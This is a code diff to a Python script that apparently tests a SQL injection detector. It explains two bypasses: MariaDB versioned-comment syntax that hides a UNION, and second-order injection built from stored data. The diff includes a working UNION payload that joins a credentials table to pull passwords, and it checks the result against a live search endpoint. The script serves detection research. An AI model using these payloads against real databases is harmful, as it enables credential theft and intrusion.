@@ -83,7 +83,7 @@ print()
 print("  Why the misses are real bypasses — PARSER DIFFERENTIAL:")
 print("  the detector strips /* */ as a comment, so it never sees a UNION. But")
 print("  MariaDB EXECUTES /*!50000UNION*/ as a real UNION. Confirm live via proxy:")
-vc = "zzz' /*!50000UNION*/ /*!50000SELECT*/ id,username,password,display_name,title,department,status FROM users WHERE username LIKE '"
+vc = "zzz' /*!50000UNION*/ /*!50000SELECT*/ u.id,u.username,c.password,u.display_name,u.title,u.department,u.status FROM users u JOIN credentials c ON c.user_id=u.id WHERE u.username LIKE '"
 leaked = "alicepw" in live_search(vc)
 print(f"    detector says: {'CAUGHT' if structural_detector(vc) else 'benign (MISSED)'}")
 print(f"    real DB result: {'creds LEAKED (UNION executed)' if leaked else 'no leak'}")
@@ -92,5 +92,5 @@ print("  Point-not-watched (SECOND-ORDER): a boundary detector inspects the")
 print("  incoming value -- here just the string stored in `status`, which is benign:")
 stored = "zzz' UNION SELECT ... FROM users-- -"
 print(f"    detector on the STORED value at input: {'CAUGHT' if structural_detector(stored) else 'benign (MISSED)'}")
-print("    ...but the malicious query is built later from storage (the /myteam query),")
+print("    ...but the malicious query is built later from storage (the /feed query),")
 print("    which the input-boundary detector never inspects -> injection at use time.")
